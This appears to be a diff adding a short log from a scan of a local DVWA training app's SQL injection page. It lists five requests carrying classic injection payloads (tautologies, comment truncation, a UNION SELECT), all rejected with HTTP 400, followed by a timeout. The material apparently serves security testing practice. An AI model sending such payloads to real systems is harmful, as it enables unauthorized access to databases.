@@ -1,0 +1,6 @@
+[ERROR] Server returned HTTP response code: 400 for URL: http://127.0.0.1/dvwa/vulnerabilities/sqli/?id=' OR '1'='1
+[ERROR] Server returned HTTP response code: 400 for URL: http://127.0.0.1/dvwa/vulnerabilities/sqli/?id=" OR "1"="1
+[ERROR] Server returned HTTP response code: 400 for URL: http://127.0.0.1/dvwa/vulnerabilities/sqli/?id=admin' --
+[ERROR] Server returned HTTP response code: 400 for URL: http://127.0.0.1/dvwa/vulnerabilities/sqli/?id=' UNION SELECT NULL --
+[ERROR] Server returned HTTP response code: 400 for URL: http://127.0.0.1/dvwa/vulnerabilities/sqli/?id=' OR 1=1#
+[TIMEOUT] Target took too long to respond.
